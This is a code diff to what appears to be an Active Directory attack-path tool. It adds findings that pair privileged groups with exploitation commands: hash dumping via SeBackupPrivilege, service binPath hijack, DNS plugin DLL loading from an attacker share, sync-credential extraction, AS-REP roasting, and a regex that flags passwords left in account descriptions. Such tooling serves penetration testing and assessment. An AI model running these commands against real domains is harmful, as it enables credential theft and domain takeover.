@@ -10,10 +10,47 @@ from __future__ import annotations
 
 from dataclasses import dataclass
 
+import re
+
+from .adcs import analyze as analyze_adcs
 from .explain import get_edge_info
 from .graphmodel import BHGraph
 
 HIGH_VALUE_HINTS = ("DOMAIN ADMINS", "ENTERPRISE ADMINS", "ADMINISTRATORS", "SCHEMA ADMINS")
+
+# Tier-0-equivalent groups: membership alone is effectively domain compromise
+# (SeBackupPrivilege -> NTDS.dit, service binPath -> SYSTEM on a DC, DNS DLL
+# -> SYSTEM, Account Operators -> Tier-0 paths, MSOL/Azure sync creds).
+TIER0_EQUIV_GROUPS = {
+    "BACKUP OPERATORS": ("critical",
+        "Backup Operators holds SeBackupPrivilege/SeRestorePrivilege on Domain Controllers - "
+        "back up the registry hives or NTDS.dit and extract every hash offline.",
+        "reg save HKLM\\SYSTEM sys.hiv & reg save HKLM\\SAM sam.hiv  (or via SeBackup: "
+        "robocopy /b + secretsdump against the copied NTDS.dit)"),
+    "SERVER OPERATORS": ("critical",
+        "Server Operators can start/stop and reconfigure services on Domain Controllers - "
+        "repoint a service binPath to your payload and get SYSTEM on the DC.",
+        "sc.exe \\\\<dc> config <svc> binPath= \"cmd /c net user ...\"  (via services.py / bloodyAD)"),
+    "PRINT OPERATORS": ("high",
+        "Print Operators can log on to DCs and load printer drivers (SeLoadDriverPrivilege) - a known "
+        "local-privesc and DC-logon primitive.",
+        "Abuse SeLoadDriverPrivilege (EoPLoadDriver) after logging on to the DC."),
+    "ACCOUNT OPERATORS": ("high",
+        "Account Operators can modify most non-protected users/groups - a common stepping stone "
+        "to control of a Tier-0-adjacent group or account (e.g. Exchange Windows Permissions).",
+        "net rpc group addmem / bloodyAD to add or reset accounts you can control."),
+    "DNSADMINS": ("high",
+        "DnsAdmins members can load an arbitrary DLL into the DNS service on a Domain Controller, "
+        "running as SYSTEM.",
+        "dnscmd <dc> /config /serverlevelplugindll \\\\<you>\\share\\evil.dll ; restart DNS (or via bloodyAD)."),
+    "AZURE ADMINS": ("high",
+        "Azure Admins / the MSOL / AAD-Connect sync account can recover the stored directory-sync "
+        "credentials, which often map to a privileged on-prem account.",
+        "Extract the AAD Connect sync creds (AADInternals Get-AADIntSyncCredentials) on the sync host."),
+}
+
+_CRED_IN_DESC = re.compile(r"(?i)\b(pass(word|wd)?|pwd|pw|cred(s|entials)?)\b\s*(is|=|:)\s*"
+                           r"(?=\S{0,64}[\d!@#$%^&*?_+~])\S{4,}")
 
 
 @dataclass
@@ -92,7 +129,7 @@ def find_quick_wins(graph: BHGraph) -> list[QuickWin]:
                 target=f"user {name}",
                 detail=f"{name} has 'Do not require Kerberos preauthentication' set, so you can "
                        "request an AS-REP for it with no credentials at all and crack it offline.",
-                command=f"GetNPUsers.py DOMAIN/ -usersfile users.txt -no-pass -dc-ip <dc>   "
+                command=f"GetNPUsers.py DOMAIN/{name.split('@')[0]} -no-pass -dc-ip <dc> -format hashcat -outputfile asrep.txt   "
                         f"# then: hashcat -m 18200 asrep.txt wordlist.txt   (target: {name})",
             ))
 
@@ -187,6 +224,61 @@ def find_quick_wins(graph: BHGraph) -> list[QuickWin]:
             command=how,
         ))
 
+    # Password-in-description: one of the most common OSCP footholds.
+    for nid, data in g.nodes(data=True):
+        if data.get("type") not in ("User", "Computer"):
+            continue
+        props = data.get("props", {})
+        desc = _ci_str(props, "description")
+        if desc and _CRED_IN_DESC.search(desc):
+            name = data.get("name", nid)
+            wins.append(QuickWin(
+                title="Credential in account description",
+                severity="high",
+                target=f"{data.get('type','?').lower()} {name}",
+                detail=f"{name}'s description field looks like it contains a password. Descriptions "
+                       "are readable by any authenticated user over LDAP - a free credential and a "
+                       "classic foothold/password-spray seed. (Value withheld; read it from the dump.)",
+                command=f"nxc ldap <dc> -u USER -p PASS --query \"(samaccountname={name.split('@')[0]})\" description "
+                        "   # or read the *_users.json description field directly",
+            ))
+
+    # Tier-0-equivalent group membership (Backup/Server/Print/Account Operators,
+    # DnsAdmins, Azure Admins) - domain compromise from the group alone.
+    for nid, data in g.nodes(data=True):
+        if data.get("type") != "Group":
+            continue
+        gname = (data.get("name") or "").upper().split("@")[0].strip()
+        spec = TIER0_EQUIV_GROUPS.get(gname)
+        if not spec:
+            continue
+        sev, why, cmd = spec
+        members = [m for m in g.predecessors(nid)
+                   if any(k == "MemberOf" for k in g.get_edge_data(m, nid) or {})]
+        live = [m for m in members
+                if g.nodes.get(m, {}).get("type") in ("User", "Computer", "Group")
+                and g.nodes.get(m, {}).get("enabled", True) is not False]
+        if not live:
+            continue
+        member_names = ", ".join(sorted(g.nodes.get(m, {}).get("name", m) for m in live)[:6])
+        wins.append(QuickWin(
+            title=f"Tier-0-equivalent group membership ({gname.title()})",
+            severity=sev,
+            target=f"group {data.get('name', nid)}",
+            detail=f"{why} Members: {member_names}.",
+            command=cmd,
+        ))
+
+    # AD CS ESC quick wins (enrol/template/CA abuse).
+    for f in analyze_adcs(graph):
+        wins.append(QuickWin(
+            title=f"AD CS {f.title}",
+            severity=f.severity,
+            target="; ".join(f.objects),
+            detail=f.detail,
+            command=f.command,
+        ))
+
     return _dedupe(wins)
 
 
@@ -196,6 +288,15 @@ def _ci_bool(props: dict, key: str, default: bool = False) -> bool:
     if isinstance(val, str):
         return val.strip().lower() in ("true", "1", "yes")
     return bool(val)
+
+
+def _ci_str(props: dict, key: str) -> str:
+    if not isinstance(props, dict):
+        return ""
+    for k, v in props.items():
+        if k.lower() == key.lower():
+            return v if isinstance(v, str) else ""
+    return ""
 
 
 def _dedupe(wins: list[QuickWin]) -> list[QuickWin]:
